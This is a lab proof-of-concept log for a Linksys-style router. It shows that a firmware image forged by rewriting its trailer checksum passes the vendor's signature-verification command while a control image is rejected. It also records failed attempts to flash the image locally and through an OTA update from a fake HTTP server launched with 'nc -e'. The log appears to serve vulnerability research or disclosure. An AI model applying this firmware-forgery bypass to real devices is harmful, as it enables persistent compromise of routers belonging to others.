@@ -1,0 +1,61 @@
+=== LAB POC BEGIN ===
+guest: armv7l product=bronx /etc/version=1.1.10.208526 uptime=109s
+vendor lighttpd listening on :80 -> 2 socket(s); firmware-started fwupd processes: 0
+--- [1] signature-verification facilities in this production image ---
+$ ls -l /etc/fwcaps.sig /etc/keydata
+ls: /etc/fwcaps.sig: No such file or directory
+ls: /etc/keydata: No such file or directory
+$ which gpg fwkey
+[exit=1]
+$ syscfg get fwup_gpg_mode / fwup_altserver_uri
+fwup_gpg_mode=''  fwup_altserver_uri=''
+--- [2] forged image (built on the host with poc/forge_linksys_img.py) ---
+$ tail -c 256 restamped.img | cut -b 1-9,33-40,41      # .LINKSYS. magic | checksum field | sign_type
+restamped.img: .LINKSYS.EEE463D20                                                                                                                                                                                                
+$ sha256sum /lab/poc/restamped.img
+c2d059c92e2837f147efa7d09f597b1e9ad0d0c11b861ed33fdf177b47bc7b91  /lab/poc/restamped.img
+$ cp restamped.img /tmp/stale.img; printf 5272FD9A > trailer checksum field      # control
+stale.img:    .LINKSYS.5272FD9A0                                                                                                                                                                                                   (same content, stock checksum -> must be rejected)
+--- [3] vendor gate: /usr/sbin/fwcc verify_signature (fwcc:264-270 -> verify_linksys_header) ---
+$ /usr/sbin/fwcc verify_signature /tmp/stale.img
+256+0 records in
+256+0 records out
+256 bytes (256B) copied, 0.289776 seconds, 883B/s
+1+0 records in
+1+0 records out
+59637504 bytes (56.9MB) copied, 49.821072 seconds, 1.1MB/s
+[exit=2]
+$ /usr/sbin/fwcc verify_signature /lab/poc/restamped.img
+256+0 records in
+256+0 records out
+256 bytes (256B) copied, 0.160163 seconds, 1.6KB/s
+1+0 records in
+1+0 records out
+59637504 bytes (56.9MB) copied, 16.055369 seconds, 3.5MB/s
+[exit=0]
+--- [4] web-upload flash script /usr/sbin/update (update:62 -> flash_erase/nandwrite :44,:47) ---
+$ /usr/sbin/update /lab/poc/restamped.img
+256+0 records in
+256+0 records out
+256 bytes (256B) copied, 0.026720 seconds, 9.4KB/s
+1+0 records in
+1+0 records out
+59637504 bytes (56.9MB) copied, 10.058434 seconds, 5.7MB/s
+/usr/sbin/update: line 70: BootPart: not found
+/usr/sbin/update: line 70: FirmwareImage: not found
+flash_erase: error!: /dev/
+             error 21 (Is a directory)
+/dev/: Is a directory
+[exit=1]
+--- [5] OTA path: vendor fwupd -m 2 -u http://127.0.0.1:8080 (attacker server, plaintext HTTP) ---
+fake update server in the guest: nc -ll -p 8080 -e /lab/www/serve.sh (logs /tmp/lab-access.log)
+listening:tcp 0 0 0.0.0.0:8080 0.0.0.0:* LISTEN 
+tcp 0 0 :::8080 :::* LISTEN 
+$ fwupd -m 2 -u http://127.0.0.1:8080 -d
+--- fwupd output (streamed) ---
+timeout: can't execute '200': No such file or directory
+[fwupd exit=127]
+--- fake update server access log (/tmp/lab-access.log) ---
+--- file(s) the vendor updater downloaded ---
+--- syslog excerpt (autofwup / fwupd) ---
+=== LAB POC END ===
